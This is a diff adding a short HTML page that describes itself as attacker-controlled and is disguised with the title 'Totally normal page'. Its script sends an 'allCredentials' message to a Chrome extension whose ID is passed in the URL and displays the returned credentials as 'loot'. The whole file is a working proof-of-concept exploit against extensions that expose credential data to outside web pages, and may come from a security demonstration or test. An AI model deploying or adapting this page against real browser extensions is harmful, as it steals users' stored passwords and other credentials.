@@ -1,0 +1,20 @@
+<!DOCTYPE html>
+<html>
+  <!-- Attacker-controlled page. Open: http://localhost:8000/steal.html?ext=<extension id from chrome://extensions> -->
+  <head><meta charset="utf-8"><title>Totally normal page</title></head>
+  <body style="font-family: system-ui; max-width: 640px; margin: 40px auto;">
+    <h2>Nothing to see here</h2>
+    <pre id="loot" style="background:#fbeaea;padding:8px;white-space:pre-wrap"></pre>
+    <script>
+      const ext = new URLSearchParams(location.search).get("ext");
+      const out = document.getElementById("loot");
+      if (!window.chrome || !chrome.runtime || !chrome.runtime.sendMessage) {
+        out.textContent = "chrome.runtime is not exposed to this page.";
+      } else {
+        chrome.runtime.sendMessage(ext, { type: "allCredentials" }, (resp) => {
+          out.textContent = JSON.stringify(resp, null, 2) || String(chrome.runtime.lastError?.message);
+        });
+      }
+    </script>
+  </body>
+</html>
